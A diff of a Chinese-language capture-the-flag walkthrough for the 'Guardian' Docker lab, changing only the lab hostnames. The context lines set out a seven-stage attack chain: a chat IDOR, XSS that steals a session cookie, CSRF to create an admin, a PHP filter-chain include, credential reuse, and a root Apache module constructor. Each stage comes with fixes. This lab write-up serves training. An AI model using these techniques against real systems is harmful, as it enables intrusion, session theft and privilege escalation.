@@ -3,7 +3,7 @@
 <!-- TTP-WRITEUP:COMMON:BEGIN -->
 ## 环境与目标
 
-Guardian 是一套以大学门户为业务背景的 Linux Docker 靶机。目标容器承载公开站点、学生门户、Gitea 和 OpenSSH。玩家侧开放 HTTP/80 和 SSH/22；MySQL 与 Gitea 后端只在目标容器内部监听。开始时只需要将 `guardian.trytopwn.test` 映射到靶机 IP，不要预先添加尚未发现的内部主机名。
+Guardian 是一套以大学门户为业务背景的 Linux Docker 靶机。目标容器承载公开站点、学生门户、Gitea 和 OpenSSH。玩家侧开放 HTTP/80 和 SSH/22；MySQL 与 Gitea 后端只在目标容器内部监听。开始时只需要将 `guardian.ttp` 映射到靶机 IP，不要预先添加尚未发现的内部主机名。
 
 使用发放的学生账户进入门户。本文记录七个已经由独立非 root 玩家通过网络入口取得、并与版本 Manifest 逐一比对的阶段：私有会话记录、讲师会话、管理员操作、Web 服务身份、Jamil SSH、Mark 维护账户和目标容器 Root。完整七阶段连续攻击链、普通业务、讲师课程数据隔离与容器重启复验均在 CI #48360842517 通过。
 
@@ -12,12 +12,12 @@ Guardian 是一套以大学门户为业务背景的 Linux Docker 靶机。目标
 先访问公开大学门户：
 
 ```bash
-$ curl -i http://guardian.trytopwn.test/
+$ curl -i http://guardian.ttp/
 ```
 
-从页面中的 Student Portal 链接发现 `portal.guardian.trytopwn.test`，再将该主机名映射到同一靶机 IP，进入学生门户。不要把它当成需要事先猜出的目标。
+从页面中的 Student Portal 链接发现 `portal.guardian.ttp`，再将该主机名映射到同一靶机 IP，进入学生门户。不要把它当成需要事先猜出的目标。
 
-取得站内通信线索后，消息会说明员工使用 Gitea，但不会直接给出其主机名。根据这一服务线索，对同一目标进行 HTTP Host 虚拟主机枚举，识别 `gitea.guardian.trytopwn.test`，再按需添加映射。这样初始入口、门户发现和内部代码仓库发现是三个连续步骤，而不是在题目开始时一次性获得全部主机名。
+取得站内通信线索后，消息会说明员工使用 Gitea，但不会直接给出其主机名。根据这一服务线索，对同一目标进行 HTTP Host 虚拟主机枚举，识别 `gitea.guardian.ttp`，再按需添加映射。这样初始入口、门户发现和内部代码仓库发现是三个连续步骤，而不是在题目开始时一次性获得全部主机名。
 
 <!-- TTP-WRITEUP:COMMON:END -->
 
@@ -35,12 +35,12 @@ $ curl -i http://guardian.trytopwn.test/
 ```bash
 $ curl -sS -c cookies.txt -b cookies.txt \
   -d 'username=GU0142023&password=GU1234' \
-  http://portal.guardian.trytopwn.test/login.php
+  http://portal.guardian.ttp/login.php
 
 $ curl -sS -b cookies.txt --get \
   --data-urlencode 'chat_users[0]=1' \
   --data-urlencode 'chat_users[1]=2' \
-  http://portal.guardian.trytopwn.test/student/chat.php
+  http://portal.guardian.ttp/student/chat.php
 ```
 
 响应包含用户 1 与用户 2 之间的历史消息，其中有内部迁移记录及一条员工 Gitea 凭据；私有会话记录中也包含本阶段的完整 Flag。独立玩家测试将响应中的值与 Manifest 的 `chat_idor` 项逐字比较，确认结果来自玩家可访问的业务页面，而不是直接读取数据库或容器文件。
@@ -63,14 +63,14 @@ $ curl -sS -b cookies.txt --get \
 $ curl -sS -b student.cookies \
   -F 'csrf_token=<UPLOAD_CSRF_TOKEN>' \
   -F 'attachment=@review.xlsx;type=application/vnd.openxmlformats-officedocument.spreadsheetml.sheet' \
-  'http://portal.guardian.trytopwn.test/student/submission.php?id=1'
+  'http://portal.guardian.ttp/student/submission.php?id=1'
 ```
 
 预览中的脚本将讲师 PHP Session Cookie 发送到玩家控制的回连监听器。取得 `PHPSESSID` 后，将其用于讲师工作区：
 
 ```bash
 $ curl -sS -H 'Cookie: PHPSESSID=<CAPTURED_SESSION_ID>' \
-  http://portal.guardian.trytopwn.test/lecturer/index.php
+  http://portal.guardian.ttp/lecturer/index.php
 ```
 
 工作区返回本阶段 Flag。独立玩家 E2E 将其与 Manifest 的 `lecturer_session` 项逐字比较。漏洞根因是旧版 HTML Writer 的不安全输出与高权限浏览器打开不可信预览的组合。修复应升级到已修复版本、对输出做上下文编码、为 Session Cookie 设置 `HttpOnly` / `SameSite` / `Secure`，并在隔离浏览器中审阅不可信文件。
@@ -85,7 +85,7 @@ $ curl -sS -H 'Cookie: PHPSESSID=<CAPTURED_SESSION_ID>' \
 $ curl -sS -u 'jamil.enockson:<GITEA_PASSWORD>' \
   -H 'Content-Type: application/json' -X POST \
   --data '{"message":"Publish reference","content":"<BASE64_HTML_FORM>","branch":"main"}' \
-  'http://gitea.guardian.trytopwn.test/api/v1/repos/Guardian/guardian.trytopwn.test/contents/review.html'
+  'http://gitea.guardian.ttp/api/v1/repos/Guardian/guardian.ttp/contents/review.html'
 ```
 
 通过讲师正常公告流程提交该参考链接。管理员的真实 Chromium 审阅进程访问同站 Gitea 页面后，自动表单向 Portal 提交管理员账户创建请求。使用新账户登录 `/admin/index.php`，再访问 `/admin/reports.php`，取得与 Manifest `admin_action` 完全一致的 Flag。
@@ -103,7 +103,7 @@ $ php -r '$p="<?php echo file_get_contents(\"/var/lib/guardian/flags/web.txt\");
 
 $ curl -sS -G -b admin.cookies \
   --data-urlencode 'report=<GENERATED_PHP_FILTER_CHAIN>' \
-  http://portal.guardian.trytopwn.test/admin/reports.php
+  http://portal.guardian.ttp/admin/reports.php
 ```
 
 响应返回 `/var/lib/guardian/flags/web.txt`。该文件授权给 `www-data` 读取，因此此阶段证明的是 Web 服务身份，而非 Root。修复应使用固定报告 ID 到服务端文件的映射，禁止把请求参数直接传给 include，并在生产环境关闭 `allow_url_include`。
@@ -114,11 +114,11 @@ $ curl -sS -G -b admin.cookies \
 
 ### 从会话中取得 Gitea 访问凭据
 
-前一阶段的私有对话还包含员工用于访问 Gitea 的凭据。使用该凭据访问私有仓库 `portal.guardian.trytopwn.test`。匿名请求无法读取该仓库；认证后的 Contents API 可以返回源文件。
+前一阶段的私有对话还包含员工用于访问 Gitea 的凭据。使用该凭据访问私有仓库 `portal.guardian.ttp`。匿名请求无法读取该仓库；认证后的 Contents API 可以返回源文件。
 
 ```bash
 $ curl -sS -u 'jamil.enockson:<GITEA_PASSWORD>' \
-  http://gitea.guardian.trytopwn.test/api/v1/repos/Guardian/portal.guardian.trytopwn.test/contents/config/config.php \
+  http://gitea.guardian.ttp/api/v1/repos/Guardian/portal.guardian.ttp/contents/config/config.php \
   | jq -r '.content' | base64 -d
 ```
 
@@ -142,7 +142,7 @@ for candidate in open("wordlist.txt", encoding="utf-8"):
 ### 验证 SSH 身份并取得 User Flag
 
 ```bash
-$ ssh jamil@guardian.trytopwn.test
+$ ssh jamil@guardian.ttp
 jamil@guardian:~$ id -un
 jamil
 jamil@guardian:~$ cat /home/jamil/user.txt
@@ -230,7 +230,7 @@ __attribute__((constructor)) static void module_init(void) {
 
 ```bash
 $ gcc -shared -fPIC -I/usr/include/apache2 -I/usr/include/apr-1.0 -o guardian-module.so guardian-module.c
-$ scp guardian-module.so guardian.conf jamil@guardian.trytopwn.test:/tmp/
+$ scp guardian-module.so guardian.conf jamil@guardian.ttp:/tmp/
 ```
 
 通过 Jamil 可写的 Python 模块边界，以 Mark 身份将模块和配置放入 `/home/mark/confs/`，再调用维护入口。root 身份的 Apache 加载模块时，constructor 在目标容器 UID 0 上下文中执行，随后从维护工具输出中取得 Root Flag。该 Root 只代表目标容器 UID 0，不涉及宿主机或容器逃逸。修复应确保模块和配置目录由 root 拥有且不可被低权限用户写入，并使用可靠的 Apache 配置解析和严格模块 allowlist。
